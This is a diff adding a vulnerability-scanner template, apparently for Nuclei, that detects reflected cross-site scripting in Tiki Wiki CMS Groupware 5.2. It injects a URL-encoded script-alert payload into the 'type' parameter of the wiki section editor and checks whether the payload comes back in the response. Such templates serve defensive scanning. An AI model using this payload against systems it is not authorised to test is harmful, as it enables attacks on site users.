@@ -1,0 +1,30 @@
+id: tikiwiki-reflected-xss
+info:
+  name: Tiki Wiki CMS Groupware 5.2 - Cross-Site Scripting
+  severity: high
+  tags:
+  - packetstorm
+  - edb
+  - xss
+  - tikiwiki
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/tiki-5.2/tiki-edit_wiki_section.php?type=%22%3E%3Cscript%3Ealert(31337)%3C/script%3E'
+  - '{{BaseURL}}/tiki-edit_wiki_section.php?type=%22%3E%3Cscript%3Ealert(31337)%3C/script%3E'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <script>alert(31337)</script>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
